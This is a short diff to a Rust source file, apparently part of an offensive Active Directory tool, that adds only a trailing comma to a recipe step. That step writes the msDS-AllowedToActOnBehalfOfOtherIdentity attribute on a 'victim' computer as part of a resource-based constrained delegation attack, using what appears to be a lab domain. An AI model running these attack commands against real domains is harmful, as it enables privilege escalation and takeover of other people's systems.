@@ -335,7 +335,7 @@ pub const RECIPES: &[Recipe] = &[
             Step {
                 title: "2) Set msDS-AllowedToActOnBehalfOfOtherIdentity on the victim",
                 commands: &[
-                    "ovt exploit rbcd --target-dn \"CN=WINTERSVS,CN=Computers,DC=sevenkingdoms,DC=local\" --attacker \"ATTACKERPC$\""
+                    "ovt exploit rbcd --target-dn \"CN=WINTERSVS,CN=Computers,DC=sevenkingdoms,DC=local\" --attacker \"ATTACKERPC$\"",
                 ],
                 note: "Write the allowed-to-act SID blob on the delegate target.",
             },
